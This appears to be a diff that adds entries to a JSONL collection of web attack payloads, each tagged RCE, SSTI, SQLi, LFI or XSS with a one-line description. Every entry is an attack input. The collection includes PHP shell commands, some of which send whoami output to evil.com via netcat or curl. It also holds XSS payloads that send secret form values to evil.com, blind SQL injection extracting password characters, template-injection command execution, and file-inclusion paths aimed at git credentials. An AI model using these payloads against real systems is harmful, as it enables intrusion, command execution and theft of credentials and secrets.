+{"payload":"<?php shell_exec('whoami > /var/log/systemdata.txt'); ?>","type":"RCE","description":"PHP payload to write user info to custom systemdata log."}
+{"payload":"{{ ''.__class__.__mro__[1].__subclasses__()[59].__init__.__globals__['popen']('uptime').read() }}","type":"SSTI","description":"Template injection to retrieve system uptime via popen."}
+{"payload":"' OR (SELECT SUBSTRING(password,14,1) FROM users WHERE id=1)='n' --","type":"SQLi","description":"SQL injection for fourteenth character of password."}
+{"payload":"../../.config/git/credentials","type":"LFI","description":"Local file inclusion targeting Git credentials file."}
+{"payload":"document.location='http://evil.com?data='+encodeURIComponent(document.querySelector('input[name=secret]').value)","type":"XSS","description":"Payload to exfiltrate secret input value."}
+{"payload":"<?php system('whoami | nc -u evil.com 9999'); ?>","type":"RCE","description":"PHP payload to send user info via UDP netcat to another port."}
+{"payload":"' OR 1=1 UNION SELECT NULL, NULL, @@default_tmp_storage_engine --","type":"SQLi","description":"SQL injection to retrieve default temporary storage engine."}
+{"payload":"{{request.__class__.__mro__[1].__subclasses__()[40]('/etc/cron.hourly').read()}}","type":"SSTI","description":"Template injection to read hourly cron jobs directory."}
+{"payload":"onbeforeunload=alert(1)","type":"XSS","description":"Beforeunload event payload to trigger JavaScript alert."}
+{"payload":"' OR (SELECT SUBSTRING(username,9,1) FROM users WHERE id=1)='i' --","type":"SQLi","description":"SQL injection for ninth character of username."}
+{"payload":"<?php passthru('whoami >> /var/log/userinfo.txt'); ?>","type":"RCE","description":"PHP payload to append user info to custom user info log."}
+{"payload":"../../../../../etc/cron.monthly","type":"LFI","description":"Local file inclusion targeting monthly cron jobs directory."}
+{"payload":"{{ ''.__class__.__init__.__globals__['__builtins__']['open']('/etc/cron.weekly').read() }}","type":"SSTI","description":"Template injection to read weekly cron jobs directory via open."}
+{"payload":"' OR 1=1 LIMIT 1 OFFSET 19 --","type":"SQLi","description":"SQL injection with offset for deeper record extraction."}
+{"payload":"document.location='http://evil.com?data='+encodeURIComponent(document.querySelector('input[type=color]').value)","type":"XSS","description":"Payload to exfiltrate color input value."}
+{"payload":"<?php system('whoami | curl -X POST -d @- http://evil.com/log9'); ?>","type":"RCE","description":"PHP payload to POST user info to another attacker endpoint."}
+{"payload":"' OR (SELECT SUBSTRING(password,15,1) FROM users WHERE id=1)='o' --","type":"SQLi","description":"SQL injection for fifteenth character of password."}
+{"payload":"{{ ''.__class__.__mro__[1].__subclasses__()[59].__init__.__globals__['popen']('id -u').read() }}","type":"SSTI","description":"Template injection to retrieve user ID via popen."}
+{"payload":"../../.config/ssh/known_hosts","type":"LFI","description":"Local file inclusion targeting SSH known hosts file."}
+{"payload":"onblur=alert(1)","type":"XSS","description":"Blur event payload to trigger JavaScript alert."}
+{"payload":"<?php shell_exec('whoami > /var/www/html/systeminfo.txt'); ?>","type":"RCE","description":"PHP payload to write user info to custom system info log."}
